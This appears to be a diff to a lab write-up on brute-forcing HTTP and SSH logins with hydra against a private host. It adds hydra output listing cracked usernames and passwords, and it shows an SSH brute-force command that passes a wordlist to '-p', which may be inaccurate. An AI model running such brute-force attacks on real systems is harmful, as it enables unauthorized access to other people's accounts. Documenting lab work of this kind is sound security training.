@@ -44,12 +44,33 @@ The `-l` switch specifies the username that hydra should use to check with the p
 
 Since we are attempting to break in to an unsecured HTTP server with no request limit, the process of guessing the passwords was completed very quickly. 
 
+**Results:**
+
+[80][http-get] host: 10.0.5.21   login: bilbo   password: Rivendell107
+
+[80][http-get] host: 10.0.5.21   login: frodo   password: 1Brandywine
+
+[80][http-get] host: 10.0.5.21   login: pippin   password: adminPippin
+
+[80][http-get] host: 10.0.5.21   login: samwise   password: RosieRosie
+
+
 ### Brute Forcing System (Linux) Accounts
 The process for guessing a linux system password is similar to the process of guessing HTTP server passwords. The difference here is we will be testing the passwords via the ssh protocol, which usually has a request limit of 3 failed logins before the connection is terminated. Fortunately for me, in this instance the ssh protocol did not tear down and seemed to have an unlimited number of failed logins allowed because I never ran into a problem where the connection was lost. The command for this process is slightly different:
 
 `hydra -l frodo -p ~/Desktop/frodo.mangled.txt 10.0.5.21 -t 64 ssh`
 
 Much of the command is the same structure as HTTP, except we are specifying the amount of threads we want hydra to use to speed of the process. 
+
+**Results:**
+
+[22][ssh] host: 10.0.5.21   login: bilbo.baggins   password: Frodo2013
+
+[22][ssh] host: 10.0.5.21   login: frodo.baggins   password: Strider2020
+
+[22][ssh] host: 10.0.5.21   login: peregrin.took   password: Peregrin123
+
+[22][ssh] host: 10.0.5.21   login: samwise.gamgee  password: Mallorn79
 
 This process took 5-10 minutes per user, compared to around 60sec per user for HTTP.
 
